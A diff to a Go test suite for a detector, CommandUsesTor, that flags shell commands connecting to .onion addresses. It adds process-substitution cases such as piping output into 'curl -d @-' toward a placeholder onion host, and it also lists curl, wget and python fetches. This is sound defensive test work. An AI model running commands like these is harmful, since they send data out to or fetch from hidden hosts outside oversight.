@@ -136,6 +136,8 @@ func TestCommandOnionURLOnlyBlocksConnectingCommands(t *testing.T) {
 		`python3 -c "import requests; requests.get('http://abcdefghijklmnop.onion/')"`, // 分からないものは止める
 		"grep x log.txt && curl http://abcdefghijklmnop.onion/",
 		"FOO=1 wget http://abcdefghijklmnop.onion/",
+		"cat <(curl http://abcdefghijklmnop.onion/)",                 // プロセス置換の中で接続する
+		"echo hi | tee >(curl -d @- http://abcdefghijklmnop.onion/)", // 同上（出力側）
 	} {
 		if got, kind := CommandUsesTor(cmd); !got || kind != "onion-url" {
 			t.Errorf("CommandUsesTor(%q) = (%v, %q), want (true, onion-url)", cmd, got, kind)
